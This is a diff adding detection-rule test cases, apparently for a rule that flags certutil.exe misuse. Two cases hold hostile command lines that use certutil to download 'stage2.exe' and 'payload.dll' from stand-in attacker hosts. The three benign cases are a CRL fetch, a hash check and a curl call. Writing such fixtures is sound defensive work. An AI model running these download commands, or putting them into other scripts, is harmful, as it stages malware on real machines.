@@ -1,0 +1,5 @@
+{"name": "tp_certutil_urlcache_exe", "expected_match": true, "event": {"Image": "C:\\Windows\\System32\\certutil.exe", "CommandLine": "certutil.exe -urlcache -f http://198.51.100.42/stage2.exe C:\\Users\\Public\\s.exe"}}
+{"name": "tp_certutil_split_https", "expected_match": true, "event": {"Image": "C:\\Windows\\SysWOW64\\certutil.exe", "CommandLine": "certutil -split -f https://cdn-update.bad-domain.test/payload.dll"}}
+{"name": "fp_certutil_microsoft_crl", "expected_match": false, "event": {"Image": "C:\\Windows\\System32\\certutil.exe", "CommandLine": "certutil.exe -urlcache -f http://crl.microsoft.com/pki/crl/products/MicRooCerAut.crl"}}
+{"name": "fp_certutil_local_hashfile", "expected_match": false, "event": {"Image": "C:\\Windows\\System32\\certutil.exe", "CommandLine": "certutil.exe -hashfile C:\\Temp\\installer.msi SHA256"}}
+{"name": "fp_unrelated_binary", "expected_match": false, "event": {"Image": "C:\\Windows\\System32\\curl.exe", "CommandLine": "curl.exe -s https://example.com/health"}}
